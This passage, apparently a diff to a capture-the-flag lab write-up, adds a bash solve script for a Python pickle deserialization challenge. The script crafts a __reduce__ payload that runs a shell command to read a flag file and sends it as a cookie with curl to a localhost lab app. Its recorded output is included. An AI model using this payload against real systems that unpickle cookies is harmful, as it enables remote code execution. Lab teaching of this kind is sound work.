@@ -137,6 +137,49 @@ cookie: gASVNQAAAAAAAACMEHJvdXRlcy5pbmplY3Rpb26UjAVQcmVmc5STlCmBlH2UjAV0aGVtZZSM
 
 **Why it works:** Pickle is a small stack-based program, not a data format. Loading it runs instructions, including "call this function". Untrusted input must use a data-only format (JSON) or be integrity-protected (HMAC) before loading.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s23 -->
+_File: `challenges/web/scripts/lab/solves/s23_pickle.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 23 Pickle deserialization from a Kali terminal: identify the cookie (gASV = pickle), inspect it safely with
+# pickletools, build a __reduce__ payload (python3 one-liner), send it with curl. LOCAL LAB ONLY.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s -c /tmp/wk/w23.jar $T/prefs >/dev/null
+raw=$(awk '$6=="prefs"{print $7}' /tmp/wk/w23.jar | tr -d '"'); echo "[*] cookie starts with ${raw:0:8} (gASV = pickle protocol 4)"
+echo "$raw" | base64 -d | python3 -m pickletools | head -6
+evil=$(python3 -c "
+import base64, pickle, subprocess
+class E:
+    def __reduce__(self): return (subprocess.check_output, (['cat', 'secret/deser_flag.txt'],))
+print(base64.b64encode(pickle.dumps(E())).decode())")
+curl -s -b "prefs=$evil" $T/prefs | tee /tmp/wk/w23 | grep -o 'FLAG{[^}]*}' | head -1
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w23 | head -1)"
+```
+<!-- END demo-kali s23 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s23 -->
+```text
+$ bash solves/s23_pickle.sh
+[*] cookie starts with gASVNQAA (gASV = pickle protocol 4)
+usage: pickletools.py [-h] [-o OUTPUT] [-m] [-l INDENTLEVEL] [-a]
+                      [-p PREAMBLE] [-t] [-v]
+                      [pickle_file ...]
+
+disassemble one or more pickle files
+
+FLAG{pickle_reduce_runs_code}
+[+] FLAG: FLAG{pickle_reduce_runs_code}
+```
+<!-- END demo-kali-output s23 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
